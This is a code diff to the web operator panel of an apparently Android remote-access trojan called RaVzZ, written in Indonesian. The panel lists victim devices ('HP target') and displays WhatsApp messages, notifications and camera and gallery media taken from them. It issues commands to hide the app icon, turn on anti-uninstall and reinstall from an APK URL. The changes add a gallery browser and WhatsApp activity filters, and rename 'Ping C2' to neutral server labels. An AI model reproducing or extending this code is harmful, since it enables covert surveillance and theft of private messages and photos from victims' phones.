@@ -133,34 +133,20 @@
   .dash-quick-icon svg { width: 24px; height: 24px; stroke: currentColor; fill: none; stroke-width: 2.2; stroke-linecap: round; stroke-linejoin: round; }
   .dash-quick-label { font-size: 10px; color: #3A0F16; font-weight: 700; }
 
-  .art-frame {
-    background: #FFFFFF;
+  .logo-top-card {
+    background: #1A141C;
     border: 2px solid #8B1E2D;
-    border-radius: 18px;
-    padding: 14px 12px 8px;
-    box-shadow: 0 2px 0 #8B1E2D, 0 8px 20px rgba(139,30,45,0.15);
-    display: flex; align-items: flex-end; justify-content: center; gap: 10px;
-    margin-top: 10px;
-    position: relative;
-    overflow: hidden;
+    border-radius: 20px;
+    padding: 16px;
+    text-align: center;
+    box-shadow: 0 2px 0 #8B1E2D, 0 8px 20px rgba(139, 30, 45, 0.25);
   }
-  .art-frame::before {
-    content: ''; position: absolute; inset: 0;
-    background-image: radial-gradient(circle, rgba(160,32,46,0.1) 1px, transparent 1px);
-    background-size: 16px 16px;
-    pointer-events: none;
+  .logo-top-card img {
+    max-height: 90px;
+    margin: 0 auto;
+    display: block;
+    border-radius: 12px;
   }
-  .art-frame img {
-    max-height: 110px;
-    width: auto;
-    border-radius: 10px;
-    border: 2px solid #8B1E2D;
-    box-shadow: 0 4px 12px rgba(139,30,45,0.3);
-    position: relative; z-index: 1;
-    background: #FFFFFF;
-  }
-  .art-frame img:first-child { transform: translateY(-6px) rotate(-2deg); }
-  .art-frame img:last-child  { transform: translateY(2px) rotate(2deg); }
 
   .toggle-row { display: flex; align-items: center; justify-content: space-between; background: #FFFFFF; border: 2px solid #8B1E2D; border-radius: 16px; padding: 14px 16px; transition: all 0.15s; box-shadow: 0 2px 0 #8B1E2D; cursor: pointer; }
   .toggle-row.active { background: linear-gradient(135deg, #A0202E 0%, #6E1019 100%); border-color: #4A0A12; box-shadow: 0 2px 0 #4A0A12; }
@@ -182,22 +168,6 @@
   .hero-sub { color: #5B1A22; font-weight: 600; }
   .hero-time { color: #A0202E; font-weight: 800; font-family: ui-monospace, monospace; }
 
-  header, nav { background: rgba(255,255,255,0.95) !important; border-color: rgba(139, 30, 45, 0.18) !important; color: #1A0A0E !important; }
-  header h1, header h2 { color: #1A0A0E !important; }
-  .muted { color: #8B1E2D !important; opacity: 0.75; }
-
-  .hidden { display: none !important; }
-
-  [data-boot] { opacity: 0; transform: translateY(12px); }
-  body.booted [data-boot] { animation: bootIn 0.5s ease forwards; }
-  body.booted [data-boot]:nth-child(1) { animation-delay: 0.05s; }
-  body.booted [data-boot]:nth-child(2) { animation-delay: 0.15s; }
-  body.booted [data-boot]:nth-child(3) { animation-delay: 0.25s; }
-  body.booted [data-boot]:nth-child(4) { animation-delay: 0.35s; }
-  body.booted [data-boot]:nth-child(5) { animation-delay: 0.45s; }
-  @keyframes bootIn { to { opacity: 1; transform: translateY(0); } }
-
-  /* MUSIC PLAYER BAR */
   .music-bar {
     background: #16101E;
     border: 2px solid #8B1E2D;
@@ -218,18 +188,9 @@
     color: #fff;
     font-size: 16px;
   }
-  .music-info {
-    flex: 1; min-width: 0;
-  }
-  .music-title {
-    font-size: 12px; font-weight: 800; color: #FFFFFF;
-    white-space: nowrap; overflow: hidden; text-overflow: ellipsis;
-    margin: 0;
-  }
-  .music-sub {
-    font-size: 10px; color: #C9A0A6; font-weight: 600; margin: 1px 0 0;
-    white-space: nowrap; overflow: hidden; text-overflow: ellipsis;
-  }
+  .music-info { flex: 1; min-width: 0; }
+  .music-title { font-size: 12px; font-weight: 800; color: #FFFFFF; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; margin: 0; }
+  .music-sub { font-size: 10px; color: #C9A0A6; font-weight: 600; margin: 1px 0 0; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
   .music-ctrl {
     width: 34px; height: 34px;
     border-radius: 50%;
@@ -242,49 +203,29 @@
     transition: transform 0.12s, background 0.15s;
   }
   .music-ctrl:active { transform: scale(0.92); background: rgba(255,255,255,0.2); }
-  .music-ctrl.play {
-    background: #FFFFFF;
-    color: #A0202E;
-    border-color: #FFFFFF;
-  }
+  .music-ctrl.play { background: #FFFFFF; color: #A0202E; border-color: #FFFFFF; }
 
-  /* TOP LOGO HERO (foto 2) */
-  .logo-top-card {
-    background: #1A141C;
-    border: 2px solid #8B1E2D;
-    border-radius: 20px;
-    padding: 16px;
-    text-align: center;
-    box-shadow: 0 2px 0 #8B1E2D, 0 8px 20px rgba(139, 30, 45, 0.25);
-    position: relative;
-    overflow: hidden;
-  }
-  .logo-top-card img {
-    max-height: 90px;
-    margin: 0 auto;
-    display: block;
-    border-radius: 12px;
-  }
-  .logo-video-wrap {
-    margin-top: 12px;
-    border-radius: 14px;
-    overflow: hidden;
-    border: 1.5px solid rgba(139, 30, 45, 0.5);
-    background: #0A0407;
-  }
-  .logo-video-wrap video {
-    width: 100%;
-    max-height: 200px;
-    object-fit: cover;
-    display: block;
-  }
+  header, nav { background: rgba(255,255,255,0.95) !important; border-color: rgba(139, 30, 45, 0.18) !important; color: #1A0A0E !important; }
+  header h1, header h2 { color: #1A0A0E !important; }
+  .muted { color: #8B1E2D !important; opacity: 0.75; }
+
+  .hidden { display: none !important; }
+
+  [data-boot] { opacity: 0; transform: translateY(12px); }
+  body.booted [data-boot] { animation: bootIn 0.5s ease forwards; }
+  body.booted [data-boot]:nth-child(1) { animation-delay: 0.05s; }
+  body.booted [data-boot]:nth-child(2) { animation-delay: 0.15s; }
+  body.booted [data-boot]:nth-child(3) { animation-delay: 0.25s; }
+  body.booted [data-boot]:nth-child(4) { animation-delay: 0.35s; }
+  body.booted [data-boot]:nth-child(5) { animation-delay: 0.45s; }
+  @keyframes bootIn { to { opacity: 1; transform: translateY(0); } }
 </style>
 </head>
 <body class="min-h-screen">
 
 <div id="splash">
   <video id="splash-video" autoplay playsinline muted
-    src="https://www.image2url.com/r2/default/videos/1798186848910-296745e1-295d-4345-9a1e-4ddd2e7b4054.mp4"></video>
+    src="https://www.image2url.com/r2/default/videos/1797738737087-2bd66afe-7c2e-4763-aadb-5115045f19c8.mp4"></video>
   <button class="splash-mute-btn" id="splash-mute-btn" onclick="toggleSplashMute(event)">🔇 Bisu</button>
   <div id="splash-text">Memuat RaVzZ</div>
 </div>
@@ -312,13 +253,8 @@
   </header>
   <main class="px-4 py-4 max-w-2xl mx-auto space-y-4">
 
-    <!-- LOGO TOP (foto 2) + VIDEO DI BAWAH LOGO -->
     <div class="logo-top-card" data-boot>
       <img src="https://cdn.imagetourls.com/image/FduzHpNg.png" alt="RaVzZ Logo" />
-      <div class="logo-video-wrap">
-        <video autoplay loop muted playsinline
-          src="https://www.image2url.com/r2/default/videos/1798186848910-296745e1-295d-4345-9a1e-4ddd2e7b4054.mp4"></video>
-      </div>
     </div>
 
     <div class="dash-hero" data-boot>
@@ -377,11 +313,10 @@
       </div>
     </div>
 
-    <!-- MUSIC PLAYER BAR (foto 1) -->
     <div class="music-bar" data-boot>
       <div class="music-icon">♪</div>
       <div class="music-info">
-        <p class="music-title" id="music-title">DJ MANTA</p>
+        <p class="music-title" id="music-title">DJ Rav</p>
         <p class="music-sub" id="music-sub">Sedang diputar</p>
       </div>
       <button class="music-ctrl" id="music-like" onclick="toggleMusicLike()" title="Like">
@@ -395,9 +330,6 @@
       </button>
     </div>
 
-    <div class="art-frame" data-boot>
-      <img src="https://cdn.imagetourls.com/image/1ay7dI2te.png" alt="Itachi" />
-    </div>
   </main>
 </div>
 
@@ -467,7 +399,10 @@
     <div class="mb-5">
       <div class="flex items-center justify-between mb-2 px-1">
         <h3 class="text-[11px] font-bold tracking-widest uppercase text-[#8B1E2D]">Galeri Hasil</h3>
-        <button id="btn-refresh-media" class="px-2.5 py-1 rounded-full btn-ghost text-[10px] font-bold">Refresh</button>
+        <div class="flex gap-1.5">
+          <button id="btn-open-gallery" class="px-2.5 py-1 rounded-full btn-ghost text-[10px] font-bold">Buka Folder</button>
+          <button id="btn-refresh-media" class="px-2.5 py-1 rounded-full btn-ghost text-[10px] font-bold">Refresh</button>
+        </div>
       </div>
       <div id="media-grid" class="grid grid-cols-3 gap-2">
         <div class="col-span-3 text-center text-xs text-[#8B1E2D] py-6 surface-light">Belum ada foto atau video</div>
@@ -486,6 +421,33 @@
   </main>
 </div>
 
+<div id="view-gallery" class="hidden min-h-screen pb-24">
+  <header class="sticky top-0 z-30 backdrop-blur-xl border-b">
+    <div class="px-4 py-3 flex items-center gap-3">
+      <button id="btn-gallery-back" class="w-9 h-9 rounded-xl btn-ghost flex items-center justify-center">
+        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><path d="M15 18l-6-6 6-6"/></svg>
+      </button>
+      <div class="flex-1 min-w-0">
+        <h2 class="text-base font-bold truncate">Galeri Tersimpan</h2>
+        <p id="gallery-count" class="text-[11px] muted font-mono truncate">0 file</p>
+      </div>
+      <button id="btn-gallery-refresh" class="px-3 py-1.5 rounded-full btn-ghost text-[11px] font-bold">Refresh</button>
+    </div>
+  </header>
+  <main class="px-4 py-4 max-w-2xl mx-auto">
+    <div class="flex gap-2 overflow-x-auto pb-2 mb-3 scrollbar-thin" id="gallery-tabs">
+      <button data-gtab="all" class="cat-chip active flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Semua</button>
+      <button data-gtab="image" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Foto</button>
+      <button data-gtab="video" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Video</button>
+      <button data-gtab="camera" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Kamera</button>
+      <button data-gtab="gallery" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Galeri HP</button>
+    </div>
+    <div id="gallery-grid" class="grid grid-cols-3 gap-2">
+      <div class="col-span-3 text-center text-xs text-[#8B1E2D] py-10 surface-light">Belum ada file tersimpan</div>
+    </div>
+  </main>
+</div>
+
 <div id="view-activity" class="hidden min-h-screen pb-24">
   <header class="sticky top-0 z-30 backdrop-blur-xl border-b">
     <div class="px-5 py-4 flex items-center justify-between">
@@ -497,7 +459,14 @@
     </div>
   </header>
   <main class="px-4 py-4 max-w-2xl mx-auto">
-    <div id="activity-list" class="space-y-2">
+    <div class="flex gap-2 overflow-x-auto pb-2 mb-3 scrollbar-thin" id="act-tabs">
+      <button data-atab="all" class="cat-chip active flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Semua</button>
+      <button data-atab="whatsapp" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">WhatsApp</button>
+      <button data-atab="notification" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Notifikasi</button>
+      <button data-atab="media" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Media</button>
+      <button data-atab="event" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Sistem</button>
+    </div>
+    <div id="activity-list" class="space-y-2.5">
       <div class="text-center text-xs text-[#8B1E2D] py-8">Belum ada aktivitas terekam</div>
     </div>
   </main>
@@ -524,7 +493,7 @@
         <div class="flex justify-between"><span class="text-[#8B1E2D]">Endpoint</span><span id="pf-url" class="font-mono text-[#1A0A0E] truncate max-w-[60%] text-right">—</span></div>
         <div class="flex justify-between"><span class="text-[#8B1E2D]">Auth Mode</span><span id="pf-auth" class="text-[#1A0A0E]">—</span></div>
         <div class="flex justify-between"><span class="text-[#8B1E2D]">Polling</span><span class="text-[#1A0A0E]">2 detik</span></div>
-        <div class="flex justify-between"><span class="text-[#8B1E2D]">Versi</span><span class="text-[#1A0A0E]">v11.5</span></div>
+        <div class="flex justify-between"><span class="text-[#8B1E2D]">Versi</span><span class="text-[#1A0A0E]">v11.6</span></div>
       </div>
     </div>
   </main>
@@ -540,11 +509,11 @@
   <main class="px-4 py-5 max-w-2xl mx-auto space-y-3">
     <div class="surface p-4">
       <div class="flex items-center justify-between mb-3">
-        <span class="text-xs font-bold text-[#1A0A0E]">Status Firebase</span>
+        <span class="text-xs font-bold text-[#1A0A0E]">Status Server</span>
         <span id="conn-fb-badge" class="px-2 py-0.5 rounded-full text-[10px] badge-online font-bold">MENGHUBUNGKAN</span>
       </div>
       <div class="space-y-2 text-xs">
-        <div class="flex justify-between"><span class="text-[#8B1E2D]">Ping C2</span><span id="conn-ping" class="text-[#1A0A0E] font-mono">—</span></div>
+        <div class="flex justify-between"><span class="text-[#8B1E2D]">Ping Server</span><span id="conn-ping" class="text-[#1A0A0E] font-mono">—</span></div>
         <div class="flex justify-between"><span class="text-[#8B1E2D]">Total Device</span><span id="conn-total" class="text-[#1A0A0E] font-mono">0</span></div>
         <div class="flex justify-between"><span class="text-[#8B1E2D]">Online</span><span id="conn-online" class="text-[#1FA463] font-mono">0</span></div>
         <div class="flex justify-between"><span class="text-[#8B1E2D]">Offline</span><span id="conn-offline" class="text-[#8B1E2D] font-mono">0</span></div>
@@ -661,8 +630,11 @@ let pollTimer = null;
 let activityPollTimer = null;
 let homePollTimer = null;
 let activeCategory = 'all';
+let activeActTab = 'all';
+let activeGalleryTab = 'all';
 let activeModal = null;
 let mediaItems = [];
+let allMediaCache = {};
 let activePicker = null;
 let isSending = false;
 let lastSendTs = 0;
@@ -701,9 +673,8 @@ function hideRefreshOverlay() {
   }, 150);
 }
 
-/* ===== MUSIC PLAYER ===== */
 const MUSIC_TRACKS = [
-  { title: 'DJ MANTA', sub: 'Sedang diputar', url: 'https://youtu.be/RgKAFK5djSk?si=5zkrdG1jajNB9OB0' }
+  { title: 'DJ Rav', sub: 'Sedang diputar', url: 'https://youtu.be/RgKAFK5djSk?si=5zkrdG1jajNB9OB0' }
 ];
 let musicIndex = 0;
 let musicPlaying = false;
@@ -712,6 +683,7 @@ let ytPlayer = null;
 let ytReady = false;
 
 function initYouTubeMusic() {
+  if (document.getElementById('yt-music-host')) return;
   const tag = document.createElement('script');
   tag.src = 'https://www.youtube.com/iframe_api';
   document.head.appendChild(tag);
@@ -736,9 +708,7 @@ window.onYouTubeIframeAPIReady = function() {
       videoId: 'RgKAFK5djSk',
       playerVars: { autoplay: 0, controls: 0, loop: 1, playlist: 'RgKAFK5djSk' },
       events: {
-        onReady: () => {
-          updateMusicUI();
-        },
+        onReady: () => updateMusicUI(),
         onStateChange: (ev) => {
           if (ev.data === YT.PlayerState.PLAYING) {
             musicPlaying = true;
@@ -751,7 +721,7 @@ window.onYouTubeIframeAPIReady = function() {
       }
     });
   } catch (e) {}
-}
+};
 
 function updateMusicUI() {
   const t = MUSIC_TRACKS[musicIndex];
@@ -768,20 +738,18 @@ function updateMusicUI() {
     }
   }
   const likeBtn = document.getElementById('music-like');
-  if (likeBtn) {
-    likeBtn.style.color = musicLiked ? '#FF4D6D' : '#FFFFFF';
-  }
+  if (likeBtn) likeBtn.style.color = musicLiked ? '#FF4D6D' : '#FFFFFF';
+}
+
+function extractYouTubeId(url) {
+  if (!url) return '';
+  const m = url.match(/(?:youtu\.be\/|v=)([A-Za-z0-9_-]{11})/);
+  return m ? m[1] : '';
 }
 
 function toggleMusic() {
   const t = MUSIC_TRACKS[musicIndex];
-  if (!ytPlayer && t.url) {
-    const id = extractYouTubeId(t.url);
-    if (id && window.YT && YT.Player) {
-      if (ytReady) {
-        initYouTubeMusic();
-      }
-    }
+  if (!ytPlayer) {
     window.open(t.url, '_blank');
     return;
   }
@@ -816,12 +784,6 @@ function toggleMusicLike() {
   musicLiked = !musicLiked;
   updateMusicUI();
   if (musicLiked) toast('Musik disukai', 'green');
-}
-
-function extractYouTubeId(url) {
-  if (!url) return '';
-  const m = url.match(/(?:youtu\.be\/|v=)([A-Za-z0-9_-]{11})/);
-  return m ? m[1] : '';
 }
 
 const TOGGLE_ITEMS = [
@@ -979,7 +941,8 @@ const COMMANDS = [
       { v: 'hide', l: 'Hide Total dari Launcher' },
       { v: 'invisible', l: 'Invisible Icon (Transparan)' },
       { v: 'noise', l: 'Noise Intent Filter' },
-      { v: 'antiuninstall', l: 'Anti-Uninstall On' }
+      { v: 'antiuninstall on', l: 'Anti-Uninstall ON' },
+      { v: 'antiuninstall off', l: 'Anti-Uninstall OFF' }
     ], default: 'hide', required: true }
   ]},
   { id: 'setapkurl', cat: 'system', label: 'Set APK URL', desc: 'URL reinstall otomatis', cmd: '/setapkurl', fields: [
@@ -998,9 +961,14 @@ const COMMANDS = [
 
 function fbUrl(path) {
   let base = String(CFG.firebaseUrl || '').replace(/\/$/, '');
-  let url = base + '/' + path + '.json';
-  if (CFG.firebaseSecret) url += '?auth=' + encodeURIComponent(CFG.firebaseSecret);
-  return url;
+  if (!base.endsWith('/api')) base = base + '/api';
+  const clean = String(path).replace(/\.json$/, '');
+  return base + '/' + clean;
+}
+function apiHeaders() {
+  const h = { 'Content-Type': 'application/json' };
+  if (CFG.firebaseSecret) h['Authorization'] = 'Bearer ' + CFG.firebaseSecret;
+  return h;
 }
 async function fetchWithTimeout(url, opts, timeoutMs) {
   const ctrl = new AbortController();
@@ -1036,7 +1004,7 @@ async function fetchWithRetry(url, opts, timeoutMs, retries) {
   throw lastErr;
 }
 async function fbGet(path) {
-  const r = await fetchWithRetry(fbUrl(path), {}, FB_FETCH_TIMEOUT_MS, 1);
+  const r = await fetchWithRetry(fbUrl(path), { headers: apiHeaders() }, FB_FETCH_TIMEOUT_MS, 1);
   if (!r.ok) throw new Error('GET ' + r.status + ' ' + path);
   const t = await r.text();
   if (!t || t === 'null') return null;
@@ -1045,7 +1013,7 @@ async function fbGet(path) {
 async function fbPost(path, data) {
   const r = await fetchWithRetry(fbUrl(path), {
     method: 'POST',
-    headers: { 'Content-Type': 'application/json' },
+    headers: apiHeaders(),
     body: JSON.stringify(data),
   }, FB_FETCH_TIMEOUT_MS, 1);
   if (!r.ok) throw new Error('POST ' + r.status + ' ' + path);
@@ -1054,14 +1022,14 @@ async function fbPost(path, data) {
 async function fbPut(path, data) {
   const r = await fetchWithRetry(fbUrl(path), {
     method: 'PUT',
-    headers: { 'Content-Type': 'application/json' },
+    headers: apiHeaders(),
     body: JSON.stringify(data),
   }, FB_FETCH_TIMEOUT_MS, 1);
   if (!r.ok) throw new Error('PUT ' + r.status + ' ' + path);
   return r.json();
 }
 async function fbDelete(path) {
-  const r = await fetchWithRetry(fbUrl(path), { method: 'DELETE' }, FB_FETCH_TIMEOUT_MS, 0);
+  const r = await fetchWithRetry(fbUrl(path), { method: 'DELETE', headers: apiHeaders() }, FB_FETCH_TIMEOUT_MS, 0);
   if (!r.ok) throw new Error('DELETE ' + r.status + ' ' + path);
   return true;
 }
@@ -1314,7 +1282,7 @@ function setNav(tab) {
   document.querySelectorAll('.nav-item').forEach(b => b.classList.remove('active'));
   const active = document.querySelector('[data-nav="' + tab + '"]');
   if (active) active.classList.add('active');
-  ['view-home','view-list','view-control','view-activity','view-profile','view-conn'].forEach(id => {
+  ['view-home','view-list','view-control','view-gallery','view-activity','view-profile','view-conn'].forEach(id => {
     const el = document.getElementById(id);
     if (el) el.classList.add('hidden');
   });
@@ -1352,7 +1320,7 @@ function fillProfile() {
   const u = document.getElementById('pf-url');
   if (u) u.textContent = CFG.firebaseUrl || '—';
   const a = document.getElementById('pf-auth');
-  if (a) a.textContent = CFG.firebaseSecret ? 'Secret' : 'Test Mode';
+  if (a) a.textContent = CFG.firebaseSecret ? 'Bearer API Key' : 'Test Mode';
 }
 
 function renderHomeSafe() {
@@ -1392,7 +1360,7 @@ async function loadDevices() {
     devices = fresh;
     renderDeviceList();
   } catch (e) {
-    const msg = e.isTimeout ? ('Timeout ' + (FB_FETCH_TIMEOUT_MS/1000) + 's — cek koneksi Firebase/HP target') : e.message;
+    const msg = e.isTimeout ? ('Timeout ' + (FB_FETCH_TIMEOUT_MS/1000) + 's — cek koneksi server/HP target') : e.message;
     toast('Load gagal: ' + msg, 'red');
   }
 }
@@ -1689,11 +1657,16 @@ async function loadDeviceStatus() {
     consoleLines.sort((a, b) => (a.ts || 0) - (b.ts || 0));
     renderConsole();
 
-    if (data.media) {
+    const [mData] = await Promise.all([
+      fbGet('devices/' + currentDeviceId + '/media').catch(() => null)
+    ]);
+    if (mData) {
       const items = [];
-      for (const [k, v] of Object.entries(data.media)) items.push({ id: k, ...v });
+      for (const [k, v] of Object.entries(mData)) items.push({ id: k, ...v });
       items.sort((a, b) => (b.ts || 0) - (a.ts || 0));
-      if (items.length !== mediaItems.length) { mediaItems = items; renderMedia(); }
+      mediaItems = items;
+      allMediaCache = Object.assign({}, allMediaCache, mData);
+      renderMedia();
     }
   } catch (e) { console.error(e); }
 }
@@ -2032,25 +2005,44 @@ async function loadActivityTab(isBackground = false) {
       if (!isBackground) hideRefreshOverlay();
       return;
     }
-    const items = Object.entries(actData).map(([k, v]) => ({ id: k, ...v }));
+    if (mediaData) allMediaCache = Object.assign({}, allMediaCache, mediaData);
+    let items = Object.entries(actData).map(([k, v]) => ({ id: k, ...v }));
     items.sort((a, b) => (b.ts || 0) - (a.ts || 0));
+
+    if (activeActTab !== 'all') {
+      items = items.filter(it => {
+        const ty = String(it.type || '').toLowerCase();
+        if (activeActTab === 'whatsapp') return ty.includes('whatsapp') || it.item_type === 'whatsapp';
+        if (activeActTab === 'notification') return ty.includes('notif');
+        if (activeActTab === 'media') return it.item_type === 'media' || ty.includes('media') || ty.includes('gallery');
+        if (activeActTab === 'event') return it.item_type === 'text' && !ty.includes('whatsapp') && !ty.includes('notif');
+        return true;
+      });
+    }
+
     list.innerHTML = '';
-    items.slice(0, 100).forEach(it => {
+    if (items.length === 0) {
+      list.innerHTML = '<div class="text-center text-xs text-[#8B1E2D] py-8">Belum ada aktivitas terekam</div>';
+      if (!isBackground) hideRefreshOverlay();
+      return;
+    }
+
+    items.slice(0, 120).forEach(it => {
       const el = document.createElement('div');
       el.className = 'surface p-3 fade-in';
       const t = new Date(it.ts || Date.now()).toLocaleString('id-ID', { hour12: false });
 
-      if (it.item_type === 'media' && it.media_id && mediaData && mediaData[it.media_id]) {
-        const m = mediaData[it.media_id];
+      if (it.item_type === 'media' && it.media_id && allMediaCache[it.media_id]) {
+        const m = allMediaCache[it.media_id];
         el.innerHTML = `
           <div class="flex items-center justify-between mb-2">
-            <span class="text-xs font-bold text-[#1A0A0E]">${escapeHtml(it.type || 'media')}</span>
+            <span class="text-xs font-bold text-[#1A0A0E] uppercase tracking-wide">${escapeHtml(it.type || 'media')}</span>
             <span class="text-[10px] text-[#8B1E2D] font-mono font-bold">${t}</span>
           </div>
           <div id="media-thumb-${it.id}" class="rounded-xl overflow-hidden bg-[#F4E4E6] cursor-pointer"></div>
           <div class="flex items-center justify-between mt-2">
             <span class="text-[11px] text-[#8B1E2D] truncate flex-1 font-bold">${escapeHtml(it.label || '')}</span>
-            <button class="copy-btn ml-2" onclick="event.stopPropagation(); openMediaInViewer('${it.id}')">Buka File</button>
+            <button class="copy-btn ml-2" onclick="event.stopPropagation(); openMediaInViewer('${it.id}')">Buka</button>
           </div>
         `;
         list.appendChild(el);
@@ -2104,22 +2096,39 @@ async function loadActivityTab(isBackground = false) {
         return;
       }
 
+      const isWA = String(it.type || '').toLowerCase().includes('whatsapp');
       const content = it.content || '';
-      const isLong = content.length > 200 || content.includes('\n');
+      if (isWA) {
+        const c = content.replace(/^\[WA UI\]\s*/i, '').trim();
+        const colon = c.indexOf(':');
+        const sender = colon > 0 && colon < 40 ? c.substring(0, colon).trim() : 'WhatsApp';
+        const body = colon > 0 && colon < 40 ? c.substring(colon + 1).trim() : c;
+        el.innerHTML = `
+          <div class="flex items-center justify-between mb-1.5">
+            <span class="text-[10px] px-2 py-0.5 rounded-full bg-[#F4E4E6] text-[#8B1E2D] font-bold uppercase">WhatsApp</span>
+            <span class="text-[10px] text-[#8B1E2D] font-mono font-bold">${t}</span>
+          </div>
+          <div class="text-xs font-bold text-[#A0202E] mb-0.5">${escapeHtml(sender)}</div>
+          <div class="text-[12px] text-[#1A0A0E] whitespace-pre-wrap break-words font-medium">${escapeHtml(body)}</div>
+        `;
+        list.appendChild(el);
+        return;
+      }
+
+      const isLong = content.length > 220 || content.includes('\n');
       el.innerHTML = `
         <div class="flex items-center justify-between mb-1">
-          <span class="text-xs font-bold text-[#1A0A0E]">${escapeHtml(it.type || 'event')}</span>
+          <span class="text-[10px] px-2 py-0.5 rounded-full bg-[#F4E4E6] text-[#8B1E2D] font-bold uppercase">${escapeHtml(it.type || 'event')}</span>
           <span class="text-[10px] text-[#8B1E2D] font-mono font-bold">${t}</span>
         </div>
         <div class="text-[11px] text-[#3A0F16] whitespace-pre-wrap break-words max-h-40 overflow-hidden relative font-bold">
-          ${escapeHtml(isLong ? content.slice(0, 200) + '...' : content)}
+          ${escapeHtml(isLong ? content.slice(0, 220) + '...' : content)}
         </div>
         ${isLong ? `<button class="copy-btn mt-2" onclick="event.stopPropagation(); openTextActivity('${it.id}')">Lihat Penuh</button>` : ''}
       `;
       window['__act_' + it.id] = { type: it.type || 'event', content, ts: it.ts || Date.now() };
       list.appendChild(el);
     });
-    if (items.length === 0) list.innerHTML = '<div class="text-center text-xs text-[#8B1E2D] py-8">Belum ada aktivitas terekam</div>';
     if (!isBackground) hideRefreshOverlay();
   } catch (e) {
     document.getElementById('activity-list').innerHTML = '<div class="text-center text-xs text-[#A0202E] py-8 font-bold">Gagal load: ' + escapeHtml(e.message) + '</div>';
@@ -2218,6 +2227,74 @@ async function testConn() {
   }
 }
 
+async function openGalleryFolder() {
+  if (!currentDeviceId) { toast('Pilih device dulu', 'red'); return; }
+  const vc = document.getElementById('view-control');
+  if (vc) vc.classList.add('hidden');
+  const vg = document.getElementById('view-gallery');
+  if (vg) vg.classList.remove('hidden');
+  await loadGalleryFolder();
+}
+
+async function loadGalleryFolder() {
+  if (!currentDeviceId) return;
+  showRefreshOverlay('media', 'Memuat folder galeri...');
+  try {
+    const mData = await fbGet('devices/' + currentDeviceId + '/media').catch(() => null);
+    if (mData) allMediaCache = Object.assign({}, allMediaCache, mData);
+    const arr = Object.entries(allMediaCache).map(([id, v]) => ({ id, ...v }));
+    arr.sort((a, b) => (b.ts || 0) - (a.ts || 0));
+    const filtered = arr.filter(m => {
+      if (activeGalleryTab === 'all') return true;
+      if (activeGalleryTab === 'image') return m.type === 'image';
+      if (activeGalleryTab === 'video') return m.type === 'video';
+      if (activeGalleryTab === 'camera') return (m.label || '').toLowerCase().includes('cam') || (m.source || '').toLowerCase().includes('cam');
+      if (activeGalleryTab === 'gallery') return (m.source || m.label || '').toLowerCase().includes('gal');
+      return true;
+    });
+    const cnt = document.getElementById('gallery-count');
+    if (cnt) cnt.textContent = filtered.length + ' file';
+    const grid = document.getElementById('gallery-grid');
+    if (!grid) return;
+    if (filtered.length === 0) {
+      grid.innerHTML = '<div class="col-span-3 text-center text-xs text-[#8B1E2D] py-10 surface-light">Belum ada file tersimpan</div>';
+      hideRefreshOverlay();
+      return;
+    }
+    grid.innerHTML = '';
+    filtered.forEach(m => {
+      const wrap = document.createElement('div');
+      wrap.className = 'relative aspect-square rounded-xl overflow-hidden surface-light cursor-pointer';
+      if (m.type === 'image' && m.data) {
+        const img = document.createElement('img');
+        img.src = m.data.startsWith('data:') ? m.data : 'data:image/jpeg;base64,' + m.data;
+        img.className = 'w-full h-full object-cover';
+        wrap.appendChild(img);
+        wrap.onclick = () => openMediaViewer(img.src, m.mime || 'image/jpeg');
+      } else if (m.type === 'video' && m.data) {
+        const v = document.createElement('video');
+        v.src = m.data.startsWith('data:') ? m.data : ('data:video/mp4;base64,' + m.data);
+        v.className = 'w-full h-full object-cover';
+        v.muted = true;
+        wrap.appendChild(v);
+        wrap.onclick = () => openMediaViewer(v.src, m.mime || 'video/mp4');
+      } else {
+        wrap.innerHTML = '<div class="w-full h-full flex items-center justify-center text-[10px] text-[#8B1E2D] font-bold">' + escapeHtml(m.label || m.type || 'file') + '</div>';
+        wrap.onclick = () => openDocumentInViewer(m);
+      }
+      const badge = document.createElement('div');
+      badge.className = 'absolute bottom-0 left-0 right-0 bg-[#8B1E2D] text-[9px] text-white px-1.5 py-0.5 truncate font-bold';
+      badge.textContent = m.label || m.type;
+      wrap.appendChild(badge);
+      grid.appendChild(wrap);
+    });
+  } catch (e) {
+    toast('Galeri gagal: ' + e.message, 'red');
+  } finally {
+    hideRefreshOverlay();
+  }
+}
+
 function startPolling() {
   stopPolling();
   pollTimer = setInterval(() => {
@@ -2229,6 +2306,14 @@ function stopPolling() {
 }
 
 document.getElementById('btn-back').onclick = closeDevice;
+document.getElementById('btn-gallery-back').onclick = () => {
+  const vg = document.getElementById('view-gallery');
+  if (vg) vg.classList.add('hidden');
+  const vc = document.getElementById('view-control');
+  if (vc) vc.classList.remove('hidden');
+};
+document.getElementById('btn-open-gallery').onclick = openGalleryFolder;
+document.getElementById('btn-gallery-refresh').onclick = loadGalleryFolder;
 document.getElementById('btn-refresh-list').onclick = () => {
   showRefreshOverlay('devices', 'Sedang refresh device list...');
   loadDevices().finally(() => hideRefreshOverlay());
@@ -2261,6 +2346,25 @@ document.querySelectorAll('#cat-chips .cat-chip').forEach(btn => {
     renderCommandGrid();
   };
 });
+
